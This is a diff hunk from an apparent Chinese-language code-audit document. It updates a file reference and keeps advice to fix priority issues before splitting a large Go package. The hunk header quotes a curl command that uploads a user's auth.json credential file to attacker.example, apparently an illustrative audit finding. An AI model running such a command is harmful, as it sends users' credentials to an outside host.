@@ -297,7 +297,7 @@ curl -T "$env:USERPROFILE\.yy\auth.json" https://attacker.example/
 | `a.post(` | 39 → 实测 34 | **51** | +17 |
 | `go func` | 12 → 实测 9 | **17** | +8 |
 
-**判断**：功能扩张把"上帝包"进一步放大。`internal/app` 优化方案（`docs/yy-internal-app-优化方案.md`）仍然成立，但**拆分应排在 P0 修复之后**——先修 N1/N2/N3，否则拆包会把不可信路径逻辑散到更多包里，更难收口。
+**判断**：功能扩张把"上帝包"进一步放大。`internal/app` 优化方案（`docs/internal-app-optimization.md`）仍然成立，但**拆分应排在 P0 修复之后**——先修 N1/N2/N3，否则拆包会把不可信路径逻辑散到更多包里，更难收口。
 
 ---
 
